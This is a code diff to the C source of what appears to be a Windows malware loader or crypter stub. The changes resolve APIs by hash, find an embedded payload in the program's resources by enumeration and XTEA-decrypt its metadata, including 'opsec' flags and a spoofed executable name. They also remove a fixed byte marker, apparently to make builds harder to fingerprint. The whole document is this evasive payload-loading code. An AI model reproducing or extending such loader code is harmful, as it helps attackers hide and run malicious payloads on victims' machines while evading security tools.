@@ -3,6 +3,7 @@
 #include "ApiHashing.h"
 #include "..\Engine\PeBuilder.h"
 #include "..\Engine\EntropyCodec.h"
+#include "..\Engine\Xtea.h"
 
 typedef HRSRC   (WINAPI *pfnFindResourceW)(HMODULE, LPCWSTR, LPCWSTR);
 typedef HGLOBAL (WINAPI *pfnLoadResource)(HMODULE, HRSRC);
@@ -10,18 +11,19 @@ typedef LPVOID  (WINAPI *pfnLockResource)(HGLOBAL);
 typedef DWORD   (WINAPI *pfnSizeofResource)(HMODULE, HRSRC);
 typedef LPVOID  (WINAPI *pfnVirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
 typedef BOOL    (WINAPI *pfnVirtualFree)(LPVOID, SIZE_T, DWORD);
+typedef BOOL    (WINAPI *pfnEnumResourceNamesW)(HMODULE, LPCWSTR, ENUMRESNAMEPROCW, LONG_PTR);
 
 #define RESOLVE_API(TYPE, HMOD, HASH) ((TYPE)GetProcAddressH(HMOD, HASH))
 
-/* Per-build RT_RCDATA resource ID marker.
- * Builder scans stub.bin for the 4-byte tag and patches bytes [4..5] with a
- * CryptGenRandom LE WORD before embedding the payload.  Default 101 keeps an
- * unpatched stub.bin usable for local debugging.
- * Tag chosen to avoid collision with the TLS guard {CA FE F0 0D}. */
-volatile BYTE g_PayloadResIdMarker[6] = {
-    0xB1, 0x0B, 0x1D, 0xE0,  /* fixed tag — Builder search key */
-    0x65, 0x00               /* LE WORD resource ID (default = 101) */
-};
+/* The output carries exactly one RT_RCDATA entry (CloneMeta never copies donor
+ * RCDATA), so the payload is found by enumeration — no per-build ID constant and
+ * no build-time marker patch in the stub image. */
+static BOOL CALLBACK EnumRcDataId(HMODULE hModule, LPCWSTR lpType, LPWSTR lpName, LONG_PTR lParam)
+{
+    (void)hModule; (void)lpType;
+    if (HIWORD(lpName) == 0) { *(WORD*)lParam = LOWORD(lpName); return FALSE; }
+    return TRUE;
+}
 
 /* GetPayloadFromResource
  *
@@ -85,9 +87,15 @@ BOOL GetPayloadFromResource(PBYTE*  ppRawPayload,
     if (!pSizeofResource) { if (pdwError) *pdwError = 93; return FALSE; }
     if (!pVirtualAlloc)   { if (pdwError) *pdwError = 94; return FALSE; }
 
-    /* Step 1: Locate and lock RT_RCDATA at the per-build ID patched into the marker.
-     * Force a read of the volatile marker so the compiler cannot constant-fold it. */
-    WORD resId = (WORD)g_PayloadResIdMarker[4] | ((WORD)g_PayloadResIdMarker[5] << 8);
+    /* Step 1: Locate and lock the single RT_RCDATA entry (the payload). */
+    pfnEnumResourceNamesW pEnumResourceNames =
+        RESOLVE_API(pfnEnumResourceNamesW, hKernel32, g_Hash_EnumResourceNamesW);
+    if (!pEnumResourceNames) { if (pdwError) *pdwError = 95; return FALSE; }
+
+    WORD resId = 0;
+    pEnumResourceNames(NULL, (LPCWSTR)10 /* RT_RCDATA */, EnumRcDataId, (LONG_PTR)&resId);
+    if (!resId) { if (pdwError) *pdwError = 100; return FALSE; }
+
     HRSRC hRes = pFindResourceW(NULL, MAKEINTRESOURCEW(resId), (LPCWSTR)10 /* RT_RCDATA */);
     if (!hRes) { if (pdwError) *pdwError = 100; return FALSE; }
 
@@ -138,6 +146,15 @@ BOOL GetPayloadFromResource(PBYTE*  ppRawPayload,
     /* Step 3: Cast found position to PAYLOAD_METADATA and read all fields by name.
      * pMagicFound points to magic (last field); subtract kMagicOffset to reach struct start. */
     PAYLOAD_METADATA* pMeta = (PAYLOAD_METADATA*)(pMagicFound - kMagicOffset);
+
+    /* The sensitive tail (exportArg..flags) is XTEA-encrypted and the resource view
+     * is read-only, so decrypt a private copy and read every field from there.
+     * Static storage: the strings handed to the caller must stay valid for the
+     * whole process lifetime. */
+    static PAYLOAD_METADATA s_meta;
+    custom_memcpy(&s_meta, pMeta, sizeof(s_meta));
+    Xtea_CryptMetadata((PBYTE)&s_meta + METADATA_ENC_OFFSET, METADATA_ENC_LENGTH, s_meta.key_salt);
+    pMeta = &s_meta;
 
     DWORD  opsecFlags    = pMeta->flags;
     LPCSTR pSpoofExePtr  = pMeta->spoof_exe;
